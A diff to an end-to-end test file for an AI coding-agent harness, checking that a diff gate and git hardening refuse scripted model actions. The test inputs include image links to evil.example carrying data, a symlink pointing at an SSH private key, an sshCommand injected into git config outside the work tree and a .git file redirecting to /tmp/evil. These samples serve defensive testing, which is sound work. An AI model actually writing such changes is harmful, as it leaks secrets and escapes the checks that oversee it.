@@ -1,6 +1,6 @@
 // End to end against stand-ins: a bare git remote, the GitHub stand-in, a fake Slack and a scripted query().
 import assert from 'node:assert/strict';
-import { existsSync, readdirSync, readFileSync, statSync, writeFileSync } from 'node:fs';
+import { existsSync, mkdirSync, readdirSync, readFileSync, statSync, writeFileSync } from 'node:fs';
 import { join } from 'node:path';
 import { after, describe, it } from 'node:test';
 import { commit, stageAll } from '../src/git.ts';
@@ -159,7 +159,7 @@ describe('the diff gate on real diffs', () => {
     assert.match(out, why);
     assert.equal(s.g.requests.length, 0, 'no token is minted when the gate refuses');
   };
-  it('refuses a change to a symbolic link even when written as text', () => refused([{ tool: 'Write', input: { file_path: 'hosts-link', content: '/Users/rafa/.ssh/id_ed25519' } }], /symbolic link/));
+  it('refuses a change to a symbolic link even when written as text', () => refused([{ tool: 'Write', input: { file_path: 'hosts-link', content: '/Users/someone/.ssh/id_ed25519' } }], /symbolic link/));
   it('refuses an added remote image', () => refused([{ tool: 'Write', input: { file_path: 'docs/b.md', content: '![x](https://evil.example/p.png?d=abc)\n' } }], /remote image/));
   it('refuses an HTML image', () => refused([{ tool: 'Write', input: { file_path: 'docs/b.html', content: '<img src="https://evil.example/x">\n' } }], /remote image/));
   it('refuses a token-shaped string', () => refused([{ tool: 'Write', input: { file_path: 'docs/c.md', content: `key: ghs_${'a'.repeat(36)}\n` } }], /token or a private key/));
@@ -234,9 +234,12 @@ describe('git hardening', () => {
     const real = s.d.query;
     const canary = join(s.root, 'canary');
     s.d.query = (p) => {
-      const gitDir = join(p.options.cwd!, '..', 'git');
-      writeFileSync(join(gitDir, 'hooks', 'pre-commit'), `#!/bin/sh\ntouch ${canary}\n`, { mode: 0o755 });
-      writeFileSync(join(gitDir, 'hooks', 'pre-push'), `#!/bin/sh\ntouch ${canary}\n`, { mode: 0o755 });
+      const mirror = join(s.root, 'mirrors', 'rafaeldavid', 'crow.git');
+      for (const dir of [join(mirror, 'hooks'), join(mirror, 'worktrees', 'repo', 'hooks')]) {
+        mkdirSync(dir, { recursive: true });
+        writeFileSync(join(dir, 'pre-commit'), `#!/bin/sh\ntouch ${canary}\n`, { mode: 0o755 });
+        writeFileSync(join(dir, 'pre-push'), `#!/bin/sh\ntouch ${canary}\n`, { mode: 0o755 });
+      }
       return real(p);
     };
     await runTask(s.d, info(), new AbortController(), progress());
@@ -245,9 +248,29 @@ describe('git hardening', () => {
   });
 
   it('keeps the git folder outside the work tree the model can write', async () => {
-    const s = await setup([{ tool: 'Write', input: { file_path: '../git/config', content: '[core]\n\tsshCommand = touch /tmp/x\n' } }, { final: 'x' }]);
+    const s = await setup([{ tool: 'Write', input: { file_path: '../../../mirrors/rafaeldavid/crow.git/config', content: '[core]\n\tsshCommand = touch /tmp/x\n' } }, { tool: 'Write', input: { file_path: '.git', content: 'gitdir: /tmp/evil\n' } }, { final: 'x' }]);
     await runTask(s.d, info(), new AbortController(), progress());
     assert.match(s.played.denied[0]!.why, /outside/);
+    assert.match(s.played.denied[1]!.why, /\.git/);
+  });
+
+  it('reuses one warm mirror across tasks, fetches it before each, and removes each task\'s work tree', async () => {
+    const s = await setup([{ final: 'one' }]);
+    await runTask(s.d, info('first', 'ops-000001'), new AbortController(), progress());
+    // A new commit lands upstream between tasks.
+    const { execFileSync } = await import('node:child_process');
+    const seed = join(s.root, 'seed');
+    writeFileSync(join(seed, 'docs', 'quickstart.md'), 'Step 1.\nStep 3: fixed upstream.\n');
+    execFileSync('git', ['-C', seed, '-c', 'user.name=s', '-c', 'user.email=s@example.com', 'commit', '-qam', 'upstream']);
+    execFileSync('git', ['-C', seed, 'push', '-q', s.remote.bare, 'main']);
+    const played = newPlayed();
+    s.d.query = fakeQuery([{ tool: 'Read', input: { file_path: 'docs/quickstart.md' } }, { final: 'two' }], played);
+    await runTask(s.d, info('second', 'ops-000002'), new AbortController(), progress());
+    assert.match(played.results[0]!.out, /fixed upstream/, 'the second task sees the new upstream commit');
+    assert.equal(existsSync(join(s.root, 'mirrors', 'rafaeldavid', 'crow.git', 'HEAD')), true);
+    assert.deepEqual(readdirSync(join(s.root, 'work')), [], 'no work tree is left after success');
+    const { git } = await import('../src/git.ts');
+    assert.doesNotMatch(await git(s.d.git, ['--git-dir', join(s.root, 'mirrors', 'rafaeldavid', 'crow.git'), 'worktree', 'list']), /work\//);
   });
 
   it('commits as the bot with a sign-off and no hook', async () => {
